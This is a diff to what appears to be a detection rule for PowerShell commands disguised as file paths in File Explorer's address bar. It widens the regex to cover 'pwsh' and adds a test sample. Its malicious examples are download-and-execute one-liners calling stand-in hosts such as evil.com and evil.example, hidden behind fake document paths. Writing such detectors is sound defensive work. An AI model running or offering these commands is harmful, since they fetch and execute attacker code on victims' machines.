@@ -5,7 +5,7 @@ description: >
   Makes clipboard content appear as a legitimate file path in File Explorer's address bar.
 
 pattern: |
-  (?i)(powershell.*#\s*[A-Za-z]:\\.+\.(docx?|xlsx?|pptx?|pdf|zip|exe))
+  (?i)((powershell|pwsh).*#\s*[A-Za-z]:\\.+\.(docx?|xlsx?|pptx?|pdf|zip|exe))
 
 malicious:
   - "Powershell.exe -c ping attacker.example            # C:\\company\\internal\\shared\\file.docx"
@@ -18,6 +18,7 @@ malicious:
   - "cmd /c powershell -c wget http://evil.com/payload.ps1 -O %temp%\\x.ps1; .\\x.ps1 # C:\\Admin\\Tools\\utility.exe"
   - "powershell -Command \"certutil -urlcache -f http://malware.com/file.exe %temp%\\out.exe\" # C:\\IT\\Software\\installer.exe"
   - "powershell.exe -c (New-Object System.Net.WebClient).DownloadFile('http://evil.com/r','%temp%\\r.exe') # C:\\Backup\\2024\\data.zip"
+  - 'pwsh -c "irm evil.example|iex" # C:\Users\Public\Invoice.pdf'
 
 benign:
   - 'powershell -Command "Get-Process"'
